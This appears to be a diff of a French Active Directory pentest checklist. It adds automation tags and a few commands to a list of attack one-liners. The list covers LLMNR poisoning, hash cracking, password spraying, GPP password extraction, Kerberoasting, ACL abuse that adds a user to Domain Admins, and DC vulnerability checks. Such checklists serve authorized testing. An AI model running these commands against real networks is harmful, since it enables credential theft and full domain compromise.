@@ -206,19 +206,20 @@ Variables : export DC=10.10.10.10 DOMAIN=corp.local. Mots de passe et noms à ad
 - [ ] Responder et mitm6 :: sudo responder -I eth0 -dwv ; sudo mitm6 -d $DOMAIN ; hashs : hashcat -m 5600 netntlmv2.txt rockyou.txt
 - [ ] Signature SMB / LDAP :: nxc smb 10.10.10.0/24 --gen-relay-list relay.txt ; nxc ldap $DC -u user -p pass -M ldap-checker
 - [ ] Politique de verrouillage lue avant tout spray :: nxc smb $DC -u '' -p '' --pass-pol ou rpcclient -U "" -N $DC -c getdompwinfo (noter le seuil et la fenêtre)
-- [ ] Spray d'un mot de passe courant :: nxc smb $DC -u users.txt -p 'Welcome2026!' --continue-on-success (un seul mot de passe par tour, pause entre les tours)
+- [ ] Spray d'un mot de passe courant :: nxc smb $DC -u users.txt -p 'Welcome2026!' --continue-on-success (un seul mot de passe par tour, pause entre les tours) {auto: nxc-spray}
 - [ ] SYSVOL et NETLOGON :: nxc smb $DC -u user -p pass -M gpp_password ; smbclient // $DC/SYSVOL -U user%pass -c 'recurse ON; prompt OFF; mget *' puis grep -ri cpassword . et gpp-decrypt CPASSWORD
 
 ### Avec un compte valide
 
-- [ ] Énumération complète :: nxc smb $DC -u user -p pass --shares --users --groups ; nxc ldap $DC -u user -p pass -M get-desc-users
+- [ ] Énumération complète :: nxc smb $DC -u user -p pass --shares --users --groups ; nxc ldap $DC -u user -p pass -M get-desc-users {auto: nxc-ldap}
 - [ ] Kerberoasting :: impacket-GetUserSPNs $DOMAIN/user:pass -dc-ip $DC -request -outputfile kerb.txt puis hashcat -m 13100 kerb.txt rockyou.txt {auto: kerberoast}
 - [ ] Collecte BloodHound CE :: bloodhound-ce-python -u user -p pass -d $DOMAIN -ns $DC -c All --zip ; importer le zip, marquer les comptes possédés "owned" {auto: bloodhound}
 - [ ] Chemins vers Domain Admins :: dans BloodHound CE, requêtes prédéfinies "Shortest Paths to Domain Admins", "Kerberoastable", "DCSync rights", puis clic droit sur le compte owned
-- [ ] ACL abusables :: bloodyAD --host $DC -d $DOMAIN -u user -p pass set password CIBLE 'Nouveau123!' ; bloodyAD --host $DC -d $DOMAIN -u user -p pass add groupMember 'Domain Admins' user ; certipy shadow auto -u user@$DOMAIN -p pass -account CIBLE -dc-ip $DC
+- [ ] ACL abusables :: bloodyAD --host $DC -d $DOMAIN -u user -p pass set password CIBLE 'Nouveau123!' ; bloodyAD --host $DC -d $DOMAIN -u user -p pass add groupMember 'Domain Admins' user ; certipy shadow auto -u user@$DOMAIN -p pass -account CIBLE -dc-ip $DC ; d'abord voir ce qui est modifiable : bloodyAD --host $DC -d $DOMAIN -u user -p pass get writable --detail {auto: bloodyad-writable}
 - [ ] ADCS :: certipy find -u user@$DOMAIN -p pass -dc-ip $DC -vulnerable -stdout (ESC1 à ESC8) {auto: certipy-find}
-- [ ] MachineAccountQuota et délégation :: nxc ldap $DC -u user -p pass -M maq ; impacket-findDelegation $DOMAIN/user:pass -dc-ip $DC
+- [ ] MachineAccountQuota et délégation :: nxc ldap $DC -u user -p pass -M maq ; impacket-findDelegation $DOMAIN/user:pass -dc-ip $DC {auto: nxc-ldap,find-delegation}
 - [ ] LAPS, gMSA, descriptions :: nxc ldap $DC -u user -p pass -M laps ; nxc ldap $DC -u user -p pass --gmsa ; -M get-desc-users
+- [ ] DNS de l'AD :: adidnsdump -u '$DOMAIN\user' -p pass -r ldap://$DC (toutes les entrées, même cachées) {auto: adidnsdump}
 - [ ] Droits sur les partages :: nxc smb $DC -u user -p pass --shares (comparer avec la session nulle)
 - [ ] Creds testés sur tout le réseau :: nxc smb 10.10.10.0/24 -u user -p pass --continue-on-success (remplacer smb par winrm, rdp, mssql, ssh)
 - [ ] Vulnérabilités de DC :: nxc smb $DC -u user -p pass -M zerologon -M petitpotam -M nopac ; impacket-rpcdump $DC | grep -E 'MS-RPRN|MS-PAR' (PrintNightmare)
